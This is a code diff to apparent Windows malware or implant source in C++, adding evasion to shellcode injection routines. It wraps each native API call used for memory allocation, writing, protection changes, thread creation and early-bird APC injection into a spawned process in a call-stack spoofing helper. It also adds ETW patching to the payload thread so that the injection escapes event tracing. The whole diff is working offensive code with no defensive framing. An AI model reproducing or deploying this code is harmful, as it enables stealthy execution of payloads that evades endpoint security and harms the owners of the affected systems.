@@ -4,6 +4,8 @@
 #include "crt/MyWstring.h"
 #include "execute.h"
 #include "api_resolver/resolver.h"
+#include "evasion/spoof/spoof_beacon.h"
+#include "evasion/patching/etw_patching.h"
 
 bool LocalShellcodeInject(const Vector<BYTE>& shellcode) {
     if (shellcode.empty()) return false;
@@ -14,7 +16,8 @@ bool LocalShellcodeInject(const Vector<BYTE>& shellcode) {
     PVOID baseAddr = nullptr;
     SIZE_T regionSize = shellcode.size();
 
-    NTSTATUS st = s_NtAllocateVirtualMemory(
+    NTSTATUS st = (NTSTATUS)SpoofV(
+        s_NtAllocateVirtualMemory,
         hProcess,
         &baseAddr,
         0,
@@ -25,7 +28,8 @@ bool LocalShellcodeInject(const Vector<BYTE>& shellcode) {
     if (st != 0 || !baseAddr) return false;
 
     SIZE_T written = 0;
-    st = s_NtWriteVirtualMemory(
+    st = (NTSTATUS)SpoofV(
+        s_NtWriteVirtualMemory,
         hProcess,
         baseAddr,
         (PVOID)shellcode.data(),
@@ -35,12 +39,13 @@ bool LocalShellcodeInject(const Vector<BYTE>& shellcode) {
     if (st != 0 || written != shellcode.size()) {
         PVOID tmp = baseAddr;
         SIZE_T sz = 0;
-        s_NtFreeVirtualMemory(hProcess, &tmp, &sz, MEM_RELEASE);
+        (void)SpoofV(s_NtFreeVirtualMemory, hProcess, &tmp, &sz, MEM_RELEASE);
         return false;
     }
 
     HANDLE hThread = nullptr;
-    st = s_NtCreateThreadEx(
+    st = (NTSTATUS)SpoofV(
+        s_NtCreateThreadEx,
         &hThread,
         THREAD_ALL_ACCESS,
         nullptr,
@@ -53,11 +58,11 @@ bool LocalShellcodeInject(const Vector<BYTE>& shellcode) {
     if (st != 0 || !hThread) {
         PVOID tmp = baseAddr;
         SIZE_T sz = 0;
-        s_NtFreeVirtualMemory(hProcess, &tmp, &sz, MEM_RELEASE);
+        (void)SpoofV(s_NtFreeVirtualMemory, hProcess, &tmp, &sz, MEM_RELEASE);
         return false;
     }
 
-    s_NtClose(hThread);
+    (void)SpoofV(s_NtClose, hThread);
 
     return true;
 }
@@ -88,7 +93,8 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
     si.cb = sizeof(si);
     PROCESS_INFORMATION pi = { 0 };
 
-    BOOL ok = MyCreateProcessW(
+    BOOL ok = (BOOL)SpoofV(
+        MyCreateProcessW,
         targetPath.c_str(),
         NULL, NULL, NULL,
         FALSE,
@@ -101,79 +107,85 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
     DEBUG_EVENT dbgEvent;
     bool breakpointHit = false;
 
-    while (MyWaitForDebugEvent(&dbgEvent, INFINITE)) {
+    while ((BOOL)SpoofV(MyWaitForDebugEvent, &dbgEvent, INFINITE)) {
         if (dbgEvent.dwDebugEventCode == EXCEPTION_DEBUG_EVENT) {
             if (dbgEvent.u.Exception.ExceptionRecord.ExceptionCode == EXCEPTION_BREAKPOINT) {
                 breakpointHit = true;
                 break;
             }
         }
-        MyContinueDebugEvent(dbgEvent.dwProcessId, dbgEvent.dwThreadId, DBG_CONTINUE);
+        (void)SpoofV(MyContinueDebugEvent, dbgEvent.dwProcessId, dbgEvent.dwThreadId, DBG_CONTINUE);
     }
 
     if (!breakpointHit) {
-        MyTerminateProcess(pi.hProcess, 1);
-        MyCloseHandle(pi.hThread);
-        MyCloseHandle(pi.hProcess);
+        (void)SpoofV(MyTerminateProcess, pi.hProcess, 1);
+        (void)SpoofV(MyCloseHandle, pi.hThread);
+        (void)SpoofV(MyCloseHandle, pi.hProcess);
         return false;
     }
 
     PVOID  pRemote    = nullptr;
     SIZE_T regionSize = (SIZE_T)shellcode.size();
 
-    NTSTATUS status = s_NtAllocateVirtualMemory(
+    NTSTATUS status = (NTSTATUS)SpoofV(
+        s_NtAllocateVirtualMemory,
         pi.hProcess, &pRemote, 0, &regionSize,
         MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
 
     if (!NT_SUCCESS(status) || !pRemote) {
-        MyTerminateProcess(pi.hProcess, 1);
-        MyCloseHandle(pi.hThread);
-        MyCloseHandle(pi.hProcess);
+        (void)SpoofV(MyTerminateProcess, pi.hProcess, 1);
+        (void)SpoofV(MyCloseHandle, pi.hThread);
+        (void)SpoofV(MyCloseHandle, pi.hProcess);
         return false;
     }
 
     SIZE_T bytesWritten = 0;
-    status = s_NtWriteVirtualMemory(
-    pi.hProcess, pRemote,
-    (PVOID)const_cast<BYTE*>(&shellcode[0]),
-    shellcode.size(), &bytesWritten);
+    status = (NTSTATUS)SpoofV(
+        s_NtWriteVirtualMemory,
+        pi.hProcess, pRemote,
+        (PVOID)const_cast<BYTE*>(&shellcode[0]),
+        shellcode.size(), &bytesWritten);
 
     if (!NT_SUCCESS(status)) {
-        MyTerminateProcess(pi.hProcess, 1);
-        MyCloseHandle(pi.hThread);
-        MyCloseHandle(pi.hProcess);
+        (void)SpoofV(MyTerminateProcess, pi.hProcess, 1);
+        (void)SpoofV(MyCloseHandle, pi.hThread);
+        (void)SpoofV(MyCloseHandle, pi.hProcess);
         return false;
     }
 
     PVOID  pBase      = pRemote;
     SIZE_T size       = shellcode.size();
     ULONG  oldProtect = 0;
-    status = s_NtProtectVirtualMemory(
+    status = (NTSTATUS)SpoofV(
+        s_NtProtectVirtualMemory,
         pi.hProcess, &pBase, &size,
         PAGE_EXECUTE_READ, &oldProtect);
 
     if (!NT_SUCCESS(status)) {
-        MyTerminateProcess(pi.hProcess, 1);
-        MyCloseHandle(pi.hThread);
-        MyCloseHandle(pi.hProcess);
+        (void)SpoofV(MyTerminateProcess, pi.hProcess, 1);
+        (void)SpoofV(MyCloseHandle, pi.hThread);
+        (void)SpoofV(MyCloseHandle, pi.hProcess);
         return false;
     }
 
-    status = s_NtQueueApcThread(
+    status = (NTSTATUS)SpoofV(
+        s_NtQueueApcThread,
         pi.hThread, pRemote, nullptr, nullptr, nullptr);
 
     if (!NT_SUCCESS(status)) {
-        MyTerminateProcess(pi.hProcess, 1);
-        MyCloseHandle(pi.hThread);
-        MyCloseHandle(pi.hProcess);
+        (void)SpoofV(MyTerminateProcess, pi.hProcess, 1);
+        (void)SpoofV(MyCloseHandle, pi.hThread);
+        (void)SpoofV(MyCloseHandle, pi.hProcess);
         return false;
     }
 
-    MyDebugActiveProcessStop(pi.dwProcessId);
-    MyWaitForSingleObject(pi.hProcess, INFINITE);
+    (void)SpoofV(MyDebugActiveProcessStop, pi.dwProcessId);
 
-    MyCloseHandle(pi.hThread);
-    MyCloseHandle(pi.hProcess);
+    // Do NOT block on the injected process: it is a long-running payload and
+    // this thread must return so it can free `cfg`. Closing the handles does
+    // not terminate the target process.
+    (void)SpoofV(MyCloseHandle, pi.hThread);
+    (void)SpoofV(MyCloseHandle, pi.hProcess);
 
     return true;
 }
@@ -181,7 +193,8 @@ bool RemoteShellcodeInject(const Vector<BYTE>& shellcode, const MyWString& targe
 DWORD WINAPI PayloadThread(LPVOID Param) {
     ThreadConfig* cfg = static_cast<ThreadConfig*>(Param);
     if (cfg) {
-        RemoteShellcodeInject(*cfg->shellcode, *cfg->targetPath);
+        (void)EtwPatchCurrentThread();
+        RemoteShellcodeInject(cfg->shellcode, cfg->targetPath);
         delete cfg;
     }
     return 0;
